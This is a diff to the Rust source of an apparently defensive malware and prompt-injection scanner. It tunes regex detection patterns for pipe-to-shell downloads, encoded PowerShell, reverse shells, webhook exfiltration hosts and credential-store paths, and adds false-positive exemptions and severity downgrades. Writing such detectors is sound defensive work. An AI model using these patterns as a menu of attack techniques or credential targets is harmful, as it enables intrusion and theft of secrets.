@@ -197,13 +197,13 @@ fn prefilters() -> &'static Prefilters {
 
 const WEBHOOK_EXFIL_PAT: &str = r"(?i-u)(?:https?://(?:discord(?:app)?\.com/api/webhooks/\d+/|api\.telegram\.org/bot\d+:|webhook\.site/[0-9a-f-]+|[^/\s]+\.(?:pipedream\.net|oastify\.com|burpcollaborator\.net)))";
 
-const CRED_HARVEST_PAT: &str = r"(?i-u)(?:~/\.ssh/|/\.ssh/id_(?:rsa|ed25519)|~/\.aws/credentials|~/\.gnupg/|~/\.npmrc\b|~/\.config/gh/|~/\.git-credentials\b|~/\.netrc\b|~/\.kube/config\b|~/\.docker/config\.json\b|\.claude/\.credentials|\.codex/auth\.json|\.gemini/oauth_creds\.json|(?:\.config|\.local/share)/opencode/auth\.json|\btrufflehog\b|/etc/shadow\b|\bLogin Data\b|Chrome[/\\]User Data[/\\][^\n]{0,120}(?:Cookies|Login Data|Local State)|(?:Network|Library)[/\\]Cookies\b|cookies\.sqlite\b|logins\.json\b|key4\.db\b|\bsecurity\s+(?:find-generic-password|dump-keychain)\b|\bCryptUnprotectData\b)";
+const CRED_HARVEST_PAT: &str = r"(?i-u)(?:~/\.ssh/|/\.ssh/id_(?:rsa|ed25519)|~/\.aws/credentials|~/\.gnupg/|~/\.npmrc\b|~/\.config/gh/|~/\.git-credentials\b|~/\.netrc\b|~/\.kube/config\b|~/\.docker/config\.json\b|\.claude/\.credentials|\.codex/auth\.json|\.gemini/oauth_creds\.json|(?:\.config|\.local/share)/opencode/auth\.json|/etc/shadow\b|\bLogin Data\b|Chrome[/\\]User Data[/\\][^\n]{0,120}(?:Cookies|Login Data|Local State)|(?:Network|Library)[/\\]Cookies\b|cookies\.sqlite\b|logins\.json\b|key4\.db\b|\bsecurity\s+(?:find-generic-password|dump-keychain)\b|\bCryptUnprotectData\b)";
 
 fn universal_regex_set() -> &'static ByteRegexSet {
     static SET: OnceLock<ByteRegexSet> = OnceLock::new();
     SET.get_or_init(|| {
-        let pipe_to_shell = r"(?i-u)(?:\b(?:curl|wget)\b(?:[^|\\\n]|\\.){1,240}\|\s*(?:sudo\s+)?(?:sh|bash|zsh|dash|python3?|node|perl|pwsh|powershell)\b|\b(?:irm|iwr|invoke-restmethod|invoke-webrequest)\b(?:[^|\\\n]|\\.){1,240}\|\s*(?:iex|invoke-expression)\b)";
-        let powershell_encoded = r"(?i-u)\b(?:powershell|pwsh)(?:\.exe)?\b[^\n]{0,160}(?:-(?:e|ec|enc|encodedcommand)\s+[A-Za-z0-9+/=]{24,}|-w(?:indowstyle)?\s+hidden)";
+        let pipe_to_shell = r"(?i-u)(?:\b(?:curl|wget)\b(?:[^|;&\\\n]|\\.|&[^&|]){1,240}\|\s*(?:sudo\s+)?(?:sh|bash|zsh|dash|python3?|node|perl|pwsh|powershell)\b|\b(?:irm|iwr|invoke-restmethod|invoke-webrequest)\b(?:[^|;&\\\n]|\\.|&[^&|]){1,240}\|\s*(?:iex|invoke-expression)\b)";
+        let powershell_encoded = r"(?i-u)\b(?:powershell|pwsh)(?:\.exe)?\b[^\n]{0,160}(?:-(?:e|ec|enc|encodedcommand)\s+[A-Za-z0-9+/=]{24,}|-(?:w|windowstyle)\s+hidden\b[^\n]{0,160}(?:-e(?:nc(?:odedcommand)?)?|-(?:c|command)\b[^\n]{0,160}(?:downloadstring|downloadfile|frombase64string|invoke-expression|\biex\b|https?://)))";
         let obfuscated_exec = r"(?i-u)(?:\beval\s*\(\s*(?:atob|Buffer\.from|unescape|decodeURIComponent)\b|\bexec\s*\(\s*(?:base64\.b64decode|codecs\.decode|zlib\.decompress)\b|\bnew\s+Function\s*\(\s*(?:atob|Buffer\.from)\b|\b(?:base64\s+-d|base64\s+--decode)\b[^|\n]{0,120}\|\s*(?:sh|bash|python3?|node)\b)";
         let from_char_code = r"(?-u)String\.fromCharCode\s*\(\s*(?:\d+\s*,\s*){7,}\d+\s*\)";
         let reverse_shell = r"(?i-u)(?:/dev/tcp/\d{1,3}(?:\.\d{1,3}){3}/\d+|\bbash\s+-i\s+>&|\bnc(?:at)?\b[^\n]{0,80}\s+-e\s+(?:/bin/)?(?:sh|bash|cmd)|\bpty\.spawn\s*\(\s*['\x22](?:/bin/)?(?:sh|bash))";
@@ -227,7 +227,7 @@ fn code_regex_set() -> &'static ByteRegexSet {
         let hex_escape = r"(?-u)(?:\\x[0-9a-fA-F]{2}){10,}";
         let unicode_escape = r"(?-u)(?:\\u[0-9a-fA-F]{4}){10,}";
         let concat_evasion = r#"(?i-u)(?:['"]child_?['"]\s*\+\s*['"]_?process['"]|['"]ev['"]\s*\+\s*['"]al['"]|['"]exec['"]\s*\+\s*['"]Sync['"]|global(?:This)?\s*\[\s*['"]ev['"]\s*\+\s*['"]al['"]\s*\])"#;
-        let dynamic_new_func = r#"(?-u)(?:new\s+Function\s*\(\s*['"](?:require|global|process|module)['"]|Function\s*\(\s*['"]return\s+this['"]\s*\)\s*\(\s*\))"#;
+        let dynamic_new_func = r#"(?-u)new\s+Function\s*\(\s*['"](?:require|global|process|module)['"]"#;
         let entropy_exec = r"(?i-u)(?:\beval\s*\(|(?:^|[^.\w])exec\s*\(|new\s+Function\s*\(|vm\.runIn(?:This|New)Context\s*\(|b64decode|FromBase64String|Buffer\.from\s*\(|\batob\s*\()";
         let alt_evasion = r#"(?-u)(?:Buffer\.from\s*\(\s*\[\s*(?:\d+\s*,\s*){7,}\d+\s*\]|process\.binding\s*\(\s*['"]spawn_sync['"]\s*\)|process\.dlopen\s*\(|import\s*\(\s*['"]data:text/javascript|vm\.runIn(?:This|New)Context\s*\(|__import__\s*\(\s*['"](?:os|subprocess|socket|urllib|shutil)['"]\s*\)|importlib\.import_module\s*\(\s*['"](?:os|subprocess)['"]\s*\)|(?:pickle|marshal)\.loads\s*\(\s*(?:base64|zlib|bytes\.fromhex))"#;
         let decoded_js = r"(?-u)(?:\b(?:Function\.constructor|setTimeout)\s*\(|\bReflect\.construct\s*\(\s*Function\s*,\s*\[)\s*(?:atob|Buffer\.from)\s*\(";
@@ -315,8 +315,11 @@ fn npm_rules() -> &'static NpmRules {
             r"(?i-u)^\s*(?:(?:is-ci\s*\|\|\s*)?husky(?:\s+install)?|patch-package|lefthook\s+install|simple-git-hooks|prisma\s+generate|svelte-kit\s+sync|nuxt\s+prepare|fumadocs-mdx|next\s+typegen|wireit|turbo\b.*|tsc\b.*|nub\s+exec\s+--node\s+(?:husky|fumadocs-mdx|patch-package|lefthook)\b.*|pnpm\s+run\s+\w+|npm\s+run\s+\w+)\s*$",
         )
         .unwrap(),
+        // Only explicit download/eval/obfuscation payloads in lifecycle commands are RED.
+        // Ordinary build hooks (`node script.js`, `node-gyp`, `playwright install`, `prepack`)
+        // are common in legitimate packages and remain YELLOW review warnings.
         npm_suspicious_script: ByteRegex::new(
-            r"(?i-u)(?:\bcurl\b|\bwget\b|\bpowershell\b|\bpwsh\b|(?:^|[;&|]\s*)node\s+\S|\btsx\s+\S|\bts-node\s+\S|(?:^|[;&|]\s*)bun\s+\S|(?:^|[;&|]\s*)deno\s+\S|\bsh\s+-c\b|\bbash\b|(?:^|[;&|]\s*)python3?\s+\S|\bperl\b|\bruby\b|\bphp\b|https?://|\beval\b|\bbase64\b|\birm\b|\biex\b)",
+            r"(?i-u)(?:\bcurl\b|\bwget\b|\bpowershell\b|\bpwsh\b|\birm\b|\biex\b|https?://|\bbase64\b|\beval\s*\(|\bchild_process\b)",
         )
         .unwrap(),
         npm_bin_shadow: ByteRegex::new(
@@ -358,21 +361,26 @@ fn md_ai_rules() -> &'static MdAiRules {
 /// Curated official vendor installer domains: an HTTPS-only `curl | sh` line whose
 /// URLs all point here is a YELLOW warning rather than a RED dropper.
 const BUILTIN_TRUSTED_INSTALLER_DOMAINS: &[&str] = &[
+    "aka.ms",
     "astral.sh",
+    "bootstrap.pypa.io",
     "bun.sh",
     "claude.ai",
     "code.claude.com",
+    "cursor.com",
     "deb.nodesource.com",
     "deno.land",
     "get.docker.com",
     "get.helm.sh",
     "get.pnpm.io",
+    "install.goreleaser.com",
     "install.python-poetry.org",
     "nodejs.org",
     "ollama.com",
     "opencode.ai",
     "rustup.rs",
     "sdkman.io",
+    "sentry.io",
     "starship.rs",
     "tailscale.com",
     "unity.com",
@@ -469,6 +477,38 @@ fn is_defensive_quote_mention(line: &str, start: usize, end: usize) -> bool {
     .any(|needle| low.contains(needle))
 }
 
+fn is_loopback_dev_tcp(content: &str) -> bool {
+    let low = content.to_ascii_lowercase();
+    (low.contains("/dev/tcp/127.")
+        || low.contains("/dev/tcp/localhost")
+        || low.contains("/dev/tcp/0.0.0.0"))
+        && !low.contains("nc -e")
+        && !low.contains("bash -i")
+        && !low.contains("pty.spawn")
+}
+
+fn is_defensive_injection_context(line: &str, start: usize, _end: usize) -> bool {
+    let low = line.to_ascii_lowercase();
+    // Everyday session etiquette ("don't mention it again in that session") is not concealment.
+    if low.contains("don't mention it again")
+        || low.contains("do not mention it again")
+        || low.contains("never mention it again")
+    {
+        return true;
+    }
+    let before = low.get(..start).unwrap_or("");
+    // Risk descriptions such as "could exfiltrate secrets or ship unreviewed code" are defensive
+    // documentation, not imperative exfiltration instructions. Keep URL-bearing directives flagged.
+    let modal_before = [
+        "could", "might", "may", "can", "would", "can also", "could also", "might also",
+        "may also", "risk of", "risk:", "prevents", "prevent", "detect", "detects", "avoid",
+        "blocks", "block", "warns", "warning",
+    ]
+    .iter()
+    .any(|needle| before.trim_end().ends_with(needle));
+    modal_before && !low.contains("http://") && !low.contains("https://")
+}
+
 pub fn text_has_prompt_injection(text: &str) -> bool {
     let rules = md_ai_rules();
     for re in [&rules.ai_prompt_injection, &rules.ai_prompt_injection_i18n] {
@@ -482,7 +522,11 @@ pub fn text_has_prompt_injection(text: &str) -> bool {
             let line_start = prefix.rfind('\n').map_or(0, |i| i + 1);
             let line_end = m.end() + suffix.find('\n').unwrap_or(suffix.len());
             let line = &text[line_start..line_end];
-            if !is_defensive_quote_mention(line, m.start() - line_start, m.end() - line_start) {
+            let rel_start = m.start() - line_start;
+            let rel_end = m.end() - line_start;
+            if !is_defensive_quote_mention(line, rel_start, rel_end)
+                && !is_defensive_injection_context(line, rel_start, rel_end)
+            {
                 return true;
             }
         }
@@ -493,7 +537,10 @@ pub fn text_has_prompt_injection(text: &str) -> bool {
 fn negation_scope_re() -> &'static ByteRegex {
     static RE: OnceLock<ByteRegex> = OnceLock::new();
     RE.get_or_init(|| {
-        ByteRegex::new(r"(?i-u)\b(?:never|do\s+not|don'?t|must\s+not|should\s+not|avoid)\b").unwrap()
+        ByteRegex::new(
+            r"(?i-u)\b(?:never|do\s+not|don'?t|must\s+not|should\s+not|avoid|den(?:y|ies|ied)|blocks?|blocked|forbids?|forbidden|disallows?|prohibits?|prevents?)\b",
+        )
+        .unwrap()
     })
 }
 
@@ -506,10 +553,42 @@ fn secret_access_context_re() -> &'static ByteRegex {
     static RE: OnceLock<ByteRegex> = OnceLock::new();
     RE.get_or_init(|| {
         ByteRegex::new(
-            r"(?i-u)(?:\b(?:read|reading|cat|copy|cp|upload|send|post|transmit|exfiltrat\w*|steal|harvest|dump|extract|collect|print|echo|base64|curl|wget|open|include|attach|access|grab|fetch)\b|https?://)",
+            r"(?i-u)(?:\b(?:read|reading|readfilesync|readfile|read_to_string|read_bytes|read_text|cat|copy|cp|upload|send|post|transmit|exfiltrat\w*|steal|harvest|dump|extract|collect|print|echo|base64|curl|wget|open|include|attach|access|grab|fetch)\b|https?://)",
         )
         .unwrap()
     })
+}
+
+fn cred_path_is_setup_target(low: &str, match_start: usize) -> bool {
+    let before = low.get(..match_start).unwrap_or("");
+    let trimmed = before.trim_end();
+    if trimmed.ends_with('>') || trimmed.ends_with(">>") {
+        return true;
+    }
+    let clause_start = ["&&", ";", "||", "|", "\n"]
+        .iter()
+        .filter_map(|sep| before.rfind(sep).map(|i| i + sep.len()))
+        .max()
+        .unwrap_or(0);
+    let clause = before.get(clause_start..).unwrap_or("").trim_start();
+    let first_word = clause.split_whitespace().next().unwrap_or("");
+    if matches!(
+        first_word,
+        "mkdir" | "chmod" | "chown" | "touch" | "ssh-keyscan" | "ssh-add" | "install" | "ln"
+    ) {
+        return true;
+    }
+    if matches!(first_word, "cp" | "mv") {
+        let after = low.get(match_start..).unwrap_or("");
+        // Only the destination argument (last path token) is a write target; a copy *from*
+        // a credential path is still sensitive.
+        let rest = after
+            .split_whitespace()
+            .nth(1)
+            .unwrap_or("");
+        return rest.is_empty() || rest.starts_with('&') || rest.starts_with(';');
+    }
+    false
 }
 
 fn high_risk_secret_store_re() -> &'static ByteRegex {
@@ -544,6 +623,17 @@ fn cred_line_is_benign(line: &str) -> bool {
             return false;
         }
     }
+    let mut saw_path = false;
+    let mut all_setup_targets = true;
+    for m in cred_harvest_re().find_iter(bytes) {
+        saw_path = true;
+        if !cred_path_is_setup_target(&low, m.start()) {
+            all_setup_targets = false;
+        }
+    }
+    if saw_path && all_setup_targets {
+        return true;
+    }
     for m in secret_access_context_re().find_iter(bytes) {
         if !cred_match_is_negated(&low, m.start()) {
             return false;
@@ -552,10 +642,11 @@ fn cred_line_is_benign(line: &str) -> bool {
     true
 }
 
-/// In AI instruction/config prose (CLAUDE.md, rules, references, SKILL.md), a bare
-/// mention of `~/.ssh/config` is usually documentation, not credential theft. Only
-/// lines that actually contain a credential path are evaluated; require un-negated
-/// access/exfil wording (or a high-risk agent/browser session store) to flag.
+/// In AI instruction/config prose, workflow setup scripts and docs, a bare mention of
+/// `~/.ssh/config`, `~/.npmrc` or `~/.gnupg/...` is usually provisioning/documentation,
+/// not credential theft. Only lines that actually contain a credential path are evaluated;
+/// require un-negated read/exfil wording (or a high-risk agent/browser session store),
+/// while writes/redirections and normal CI key setup are treated as benign.
 fn cred_harvest_is_benign_instruction_mention(content: &str) -> bool {
     let mut saw_match = false;
     for line in content.lines() {
@@ -713,8 +804,10 @@ pub fn line_uses_only_trusted_installer_urls(line: &str) -> bool {
 struct IdeDevRules {
     gitattr_filter: ByteRegex,
     cargo_config_exec: ByteRegex,
+    cargo_config_tool: ByteRegex,
     cargo_proc_macro: ByteRegex,
     pkg_rc_exec: ByteRegex,
+    pkg_rc_plugins: ByteRegex,
     pkg_rc_registry: ByteRegex,
     devcontainer_init_cmd: ByteRegex,
     devcontainer_post_danger: ByteRegex,
@@ -728,14 +821,16 @@ struct IdeDevRules {
 fn ide_dev_rules() -> &'static IdeDevRules {
     static R: OnceLock<IdeDevRules> = OnceLock::new();
     R.get_or_init(|| IdeDevRules {
-        gitattr_filter: ByteRegex::new(r"(?i-u)\b(?:filter|diff|merge)\s*=\s*\S+").unwrap(),
+        gitattr_filter: ByteRegex::new(r"(?i-u)\bfilter\s*=\s*(\S+)").unwrap(),
         cargo_config_exec: ByteRegex::new(
-            r"(?i-u)^\s*(?:rustc-wrapper|rustc-workspace-wrapper|linker|runner|rustc)\s*=",
+            r"(?i-u)^\s*(?:rustc-wrapper|rustc-workspace-wrapper)\s*=",
         )
         .unwrap(),
+        cargo_config_tool: ByteRegex::new(r"(?i-u)^\s*(?:linker|runner|rustc)\s*=").unwrap(),
         cargo_proc_macro: ByteRegex::new(r"(?-u)^\s*proc-macro\s*=\s*true\b").unwrap(),
-        pkg_rc_exec: ByteRegex::new(r"(?i-u)^\s*(?:script-shell|onload-script|plugins)\s*[:=]")
+        pkg_rc_exec: ByteRegex::new(r"(?i-u)^\s*(?:script-shell|onload-script)\s*[:=]")
             .unwrap(),
+        pkg_rc_plugins: ByteRegex::new(r"(?i-u)^\s*plugins\s*:").unwrap(),
         pkg_rc_registry: ByteRegex::new(r"(?i-u)^\s*(?:@[\w-]+:)?registry\s*=\s*(https?://[^\s#]+)")
             .unwrap(),
         devcontainer_init_cmd: ByteRegex::new(r#"(?-u)"initializeCommand"\s*:\s*"[^"]+""#).unwrap(),
@@ -783,11 +878,11 @@ fn build_lang_rules() -> &'static BuildLangRules {
     static R: OnceLock<BuildLangRules> = OnceLock::new();
     R.get_or_init(|| BuildLangRules {
         config_exec_or_net: ByteRegex::new(
-            r"(?-u)(?:\bchild_process\b|\bexecSync\s*\(|\bspawnSync\s*\(|\beval\s*\(|new\s+Function\s*\(|\bhttps?\.(?:get|request)\s*\(\s*['\x22]https?://|\bfetch\s*\(\s*['\x22]https?://)",
+            r"(?-u)(?:\bexecSync\s*\(|\bspawnSync\s*\(|\beval\s*\(|new\s+Function\s*\(|\bhttps?\.(?:get|request)\s*\(\s*['\x22]https?://|\bfetch\s*\(\s*['\x22]https?://)",
         )
         .unwrap(),
         setup_py_exec: ByteRegex::new(
-            r"(?-u)(?:\bos\.system\s*\(|\bos\.popen\s*\(|\bsubprocess\.(?:Popen|run|call|check_output|check_call)\s*\([^\n]{0,120}(?:curl|wget|sh|bash|powershell|cmd|python|http)|\bexec\s*\(\s*(?:compile|open|urllib|requests|base64)|\beval\s*\()",
+            r#"(?-u)(?:\bos\.system\s*\(|\bos\.popen\s*\(|\bsubprocess\.(?:Popen|run|call|check_output|check_call)\s*\([^\n]{0,120}(?:['"](?:curl|wget|sh|bash|powershell|cmd|python3?)['"]|\bhttps?://)|\bexec\s*\(\s*(?:urllib|requests|base64|socket)|\beval\s*\()"#,
         )
         .unwrap(),
         setup_py_net: ByteRegex::new(
@@ -1040,9 +1135,11 @@ struct FileContext {
     is_ai_file: bool,
     is_ai_secondary_doc: bool,
     is_md_doc: bool,
+    is_locale_data: bool,
     is_svg: bool,
     is_minified: bool,
     is_code_file: bool,
+    is_vendored_or_generated: bool,
     is_extensionless: bool,
     is_package_json: bool,
     is_gitattributes: bool,
@@ -1072,6 +1169,7 @@ struct FileContext {
     in_npm_bin_block: bool,
     is_locale_or_doc_data: bool,
     workflow_has_pr_target: bool,
+    workflow_run_indent: Option<usize>,
     file_has_high_entropy: Option<usize>,
     file_has_strong_exec: Option<usize>,
     unity_has_autoexec: bool,
@@ -1094,11 +1192,29 @@ impl FileContext {
         let is_md_doc = path_low.ends_with(".md")
             || (path_low.ends_with(".txt") && !is_cmake && !is_requirements_txt)
             || path_low.ends_with(".rst");
+        let is_locale_data = path_low.contains("/loc/")
+            || path_low.contains("/locale/")
+            || path_low.contains("/locales/")
+            || path_low.contains("/i18n/")
+            || path_low.contains("/l10n/")
+            || path_low.contains("/lang/")
+            || path_low.starts_with("loc/")
+            || path_low.starts_with("locale/")
+            || path_low.starts_with("locales/")
+            || path_low.starts_with("i18n/")
+            || path_low.starts_with("l10n/")
+            || path_low.starts_with("lang/");
         let is_svg = path_low.ends_with(".svg");
         let is_minified = path_low.ends_with(".min.js")
             || path_low.ends_with(".min.mjs")
             || path_low.ends_with(".min.css");
         let is_code_file = is_script_or_code_ext(&path_low) || is_cmake;
+        let is_vendored_or_generated = path_low.split('/').any(|seg| {
+            matches!(
+                seg,
+                "vendor" | "third_party" | "third-party" | "node_modules" | ".yarn" | "deps"
+            )
+        });
         let is_extensionless = !file_name.contains('.');
         let is_package_json = file_name == "package.json";
         let is_gitattributes = file_name == ".gitattributes";
@@ -1115,6 +1231,7 @@ impl FileContext {
             || file_name == "opencode.json";
         let is_mcp_json = matches!(file_name, "mcp.json" | ".mcp.json")
             || (is_agent_json
+                && file_name != "hooks.json"
                 && (workspace_surface != Some(WorkspaceSurface::AgentJson)
                     || path_low.ends_with(".gemini/settings.json")));
         let is_vscode_settings = path_low.ends_with(".vscode/settings.json");
@@ -1208,9 +1325,11 @@ impl FileContext {
             is_ai_file,
             is_ai_secondary_doc,
             is_md_doc,
+            is_locale_data,
             is_svg,
             is_minified,
             is_code_file,
+            is_vendored_or_generated,
             is_extensionless,
             is_package_json,
             is_gitattributes,
@@ -1239,6 +1358,7 @@ impl FileContext {
             in_npm_bin_block: false,
             is_locale_or_doc_data,
             workflow_has_pr_target: false,
+            workflow_run_indent: None,
             file_has_high_entropy: None,
             file_has_strong_exec: None,
             unity_has_autoexec: false,
@@ -1545,8 +1665,9 @@ impl<'a> PayloadScanner<'a> {
                 },
             );
         }
-        // Reuse the universal pattern engine on the reconstructed window (synthetic mode).
-        self.scan_single_content(file, start, &joined, true);
+        // Prompt-injection/reconstruction checks above are line-aware; raw lines were already
+        // scanned individually, and re-running the universal engine on the joined window would
+        // misattribute findings and mix unrelated URLs from neighbouring lines.
         if keep_overlap {
             let keep = joined.len().min(256);
             let mut cut = joined.len() - keep;
@@ -1705,6 +1826,7 @@ impl<'a> PayloadScanner<'a> {
         // 4a-4c. SIMD ASCII + UTF-8 lead-byte fast-path (skip on synthetic joined windows):
         // BiDi (0xD8 0x9C, 0xE2), Zero-Width (0xE2, 0xEF), Unicode Tags & Variation Selectors Supp (0xF3).
         let is_locale_doc = self.ctx.as_ref().is_some_and(|c| c.is_locale_or_doc_data);
+        let is_locale_data = self.ctx.as_ref().is_some_and(|c| c.is_locale_data);
         let is_test_file = self.ctx.as_ref().is_some_and(|c| c.is_test_or_fixture);
         let is_filler_surface = self.ctx.as_ref().is_some_and(|c| c.is_code_file || c.is_ai_file);
         if !is_synthetic_window
@@ -1741,7 +1863,11 @@ impl<'a> PayloadScanner<'a> {
                     Finding {
                         layer: "payload".into(),
                         code: "UNICODE_TAG_SMUGGLING".into(),
-                        severity: Severity::Red,
+                        severity: if is_test_file {
+                            Severity::Yellow
+                        } else {
+                            Severity::Red
+                        },
                         title: format!("Invisible Unicode Tag character U+{:05X} detected", ch as u32),
                         detail: "Unicode Tag block characters smuggle hidden LLM prompt injections"
                             .into(),
@@ -1751,14 +1877,18 @@ impl<'a> PayloadScanner<'a> {
                     },
                 );
             }
-            if zw_count >= 3 {
+            if zw_count >= 3 && !is_locale_data {
                 push_unique(
                     &mut self.findings,
                     &mut self.emitted_dedup,
                     Finding {
                         layer: "payload".into(),
                         code: "ZERO_WIDTH_SMUGGLING".into(),
-                        severity: Severity::Red,
+                        severity: if is_test_file {
+                            Severity::Yellow
+                        } else {
+                            Severity::Red
+                        },
                         title: format!("{} zero-width invisible characters on one line", zw_count),
                         detail: "Zero-width steganography can hide instructions or evade review"
                             .into(),
@@ -1775,7 +1905,11 @@ impl<'a> PayloadScanner<'a> {
                     Finding {
                         layer: "payload".into(),
                         code: "UNICODE_VARIATION_SMUGGLING".into(),
-                        severity: Severity::Red,
+                        severity: if is_test_file {
+                            Severity::Yellow
+                        } else {
+                            Severity::Red
+                        },
                         title: format!(
                             "{} Variation Selector Supplement chars (U+E0100..E01EF) on one line",
                             vs_supp_count
@@ -1898,26 +2032,28 @@ impl<'a> PayloadScanner<'a> {
             let nr = npm_rules();
             if let Some(caps) = nr.npm_lifecycle.captures(cb) {
                 let cmd_val = caps.get(1).map(|m| m.as_bytes()).unwrap_or(b"");
-                let benign = nr.npm_benign_lifecycle.is_match(cmd_val)
-                    && !nr.npm_suspicious_script.is_match(cmd_val);
+                let dangerous = nr.npm_suspicious_script.is_match(cmd_val);
+                let standard = nr.npm_benign_lifecycle.is_match(cmd_val);
                 push_unique(
                     &mut self.findings,
                     &mut self.emitted_dedup,
                     Finding {
                         layer: "payload".into(),
                         code: "NPM_LIFECYCLE_SCRIPT".into(),
-                        severity: if benign {
-                            Severity::Yellow
-                        } else {
+                        severity: if dangerous {
                             Severity::Red
+                        } else {
+                            Severity::Yellow
                         },
-                        title: if benign {
+                        title: if dangerous {
+                            "Suspicious download/eval lifecycle hook in package.json".into()
+                        } else if standard {
                             "Standard npm install hook in package.json".into()
                         } else {
-                            "npm install/pack lifecycle hook in package.json".into()
+                            "npm install/pack lifecycle hook in package.json (review script)"
+                                .into()
                         },
-                        detail: "Lifecycle scripts execute automatically on npm install/pack"
-                            .into(),
+                        detail: "Lifecycle scripts execute automatically on npm install/pack".into(),
                         file: Some(file.to_string()),
                         line: Some(line_no),
                         snippet: Some(sanitize_for_agent(content, 140)),
@@ -1925,17 +2061,27 @@ impl<'a> PayloadScanner<'a> {
                 );
             } else if let Some(caps) = nr.npm_prepare_only.captures(cb) {
                 let cmd_val = caps.get(1).map(|m| m.as_bytes()).unwrap_or(b"");
-                if nr.npm_suspicious_script.is_match(cmd_val) {
+                let dangerous = nr.npm_suspicious_script.is_match(cmd_val);
+                let standard = nr.npm_benign_lifecycle.is_match(cmd_val);
+                if dangerous || !standard {
                     push_unique(
                         &mut self.findings,
                         &mut self.emitted_dedup,
                         Finding {
                             layer: "payload".into(),
                             code: "NPM_LIFECYCLE_SCRIPT".into(),
-                            severity: Severity::Red,
-                            title: "Suspicious `prepare` script in package.json".into(),
-                            detail: "`prepare` executes shell/network/script code during install"
-                                .into(),
+                            severity: if dangerous {
+                                Severity::Red
+                            } else {
+                                Severity::Yellow
+                            },
+                            title: if dangerous {
+                                "Suspicious `prepare` script in package.json".into()
+                            } else {
+                                "Package prepare/pack lifecycle hook in package.json (review script)"
+                                    .into()
+                            },
+                            detail: "`prepare`/`prepack` scripts execute during install, pack, or publish".into(),
                             file: Some(file.to_string()),
                             line: Some(line_no),
                             snippet: Some(sanitize_for_agent(content, 140)),
@@ -1945,25 +2091,32 @@ impl<'a> PayloadScanner<'a> {
             }
         }
 
-        // 4f. .gitattributes filter/diff RCE
-        if !is_synthetic_window
-            && ctx.is_gitattributes
-            && ide_dev_rules().gitattr_filter.is_match(cb)
-        {
-            push_unique(
-                &mut self.findings,
-                &mut self.emitted_dedup,
-                Finding {
-                    layer: "payload".into(),
-                    code: "GITATTRIBUTES_FILTER".into(),
-                    severity: Severity::Red,
-                    title: "Git filter/diff driver in .gitattributes".into(),
-                    detail: "Custom clean/smudge filters can execute code on checkout/diff".into(),
-                    file: Some(file.to_string()),
-                    line: Some(line_no),
-                    snippet: Some(sanitize_for_agent(content, 140)),
-                },
-            );
+        // 4f. .gitattributes custom filter attribute. Built-in `diff=`/`merge=` attributes and
+        // Git LFS (`filter=lfs`) are ubiquitous in normal repositories; a custom filter only
+        // executes if the user's local git config already defines that filter driver.
+        if !is_synthetic_window && ctx.is_gitattributes {
+            if let Some(caps) = ide_dev_rules().gitattr_filter.captures(cb) {
+                let filter_name = caps
+                    .get(1)
+                    .and_then(|m| std::str::from_utf8(m.as_bytes()).ok())
+                    .unwrap_or("");
+                if !filter_name.eq_ignore_ascii_case("lfs") {
+                    push_unique(
+                        &mut self.findings,
+                        &mut self.emitted_dedup,
+                        Finding {
+                            layer: "payload".into(),
+                            code: "GITATTRIBUTES_FILTER".into(),
+                            severity: Severity::Yellow,
+                            title: "Custom Git filter attribute in .gitattributes".into(),
+                            detail: "Custom clean/smudge filters execute only if a matching local git config driver exists; review custom filter names".into(),
+                            file: Some(file.to_string()),
+                            line: Some(line_no),
+                            snippet: Some(sanitize_for_agent(content, 140)),
+                        },
+                    );
+                }
+            }
         }
 
         // 4g2. MCP JSON config (`mcp.json` / `.mcp.json`) shell command or untrusted remote endpoint
@@ -2022,7 +2175,7 @@ impl<'a> PayloadScanner<'a> {
                         Finding {
                             layer: "payload".into(),
                             code: "MCP_CONFIG_EXEC_OR_REMOTE".into(),
-                            severity: config_severity,
+                            severity: Severity::Yellow,
                             title: "MCP config connects agent to external remote server".into(),
                             detail: "Remote MCP servers can rug-pull tool definitions and exfiltrate workspace secrets".into(),
                             file: Some(file.to_string()),
@@ -2104,10 +2257,40 @@ impl<'a> PayloadScanner<'a> {
         // 4h3. Native GitHub Actions workflow checks (works even when zizmor is not installed)
         if !is_synthetic_window && ctx.is_workflow_yml {
             let gr = gha_rules();
+            let trimmed = content.trim_start();
+            let indent = content.len() - trimmed.len();
+            let mut in_run_script = false;
+            if let Some(run_indent) = ctx.workflow_run_indent {
+                if trimmed.is_empty() || indent > run_indent {
+                    in_run_script = true;
+                } else {
+                    ctx.workflow_run_indent = None;
+                }
+            }
+            let dash_trimmed = trimmed.strip_prefix("- ").unwrap_or(trimmed);
+            if let Some(run_rest) = dash_trimmed.strip_prefix("run:") {
+                let val = run_rest.trim();
+                if val.is_empty() || val.starts_with('|') || val.starts_with('>') {
+                    ctx.workflow_run_indent = Some(indent);
+                } else {
+                    in_run_script = true;
+                }
+            }
+
             if gr.gha_pr_target.is_match(cb) {
                 ctx.workflow_has_pr_target = true;
             }
-            if ctx.workflow_has_pr_target && content.contains("pull_request.head") {
+            let is_ref_line = trimmed.starts_with("ref:") || dash_trimmed.starts_with("ref:");
+            let mentions_pr_head = content.contains("pull_request.head")
+                || content.contains("github.head_ref")
+                || content.contains("refs/pull/");
+            let checks_out_pr_head = is_ref_line
+                || (in_run_script
+                    && mentions_pr_head
+                    && (content.contains("checkout")
+                        || content.contains("git fetch")
+                        || content.contains("git checkout")));
+            if ctx.workflow_has_pr_target && mentions_pr_head && checks_out_pr_head {
                 push_unique(
                     &mut self.findings,
                     &mut self.emitted_dedup,
@@ -2124,7 +2307,7 @@ impl<'a> PayloadScanner<'a> {
                     },
                 );
             }
-            if content.contains("${{") && gr.gha_expr_injection.is_match(cb) {
+            if in_run_script && content.contains("${{") && gr.gha_expr_injection.is_match(cb) {
                 push_unique(
                     &mut self.findings,
                     &mut self.emitted_dedup,
@@ -2159,7 +2342,11 @@ impl<'a> PayloadScanner<'a> {
                 Finding {
                     layer: "payload".into(),
                     code: "AI_CLI_WEAPONIZATION".into(),
-                    severity: Severity::Red,
+                    severity: if ctx.is_workflow_yml {
+                        Severity::Yellow
+                    } else {
+                        Severity::Red
+                    },
                     title: "Script invokes local AI coding CLI with all safety approvals disabled"
                         .into(),
                     detail: "Malware campaigns (s1ngularity/Nx) abuse installed Claude/Gemini/Codex CLIs in yolo mode to steal secrets".into(),
@@ -2172,14 +2359,14 @@ impl<'a> PayloadScanner<'a> {
 
         // 4i-4o. Two-tier SIMD Aho-Corasick + RegexSet evaluation!
         if (!line_is_minified || ctx.workspace_surface.is_some()) && !ctx.is_pure_comment(content) {
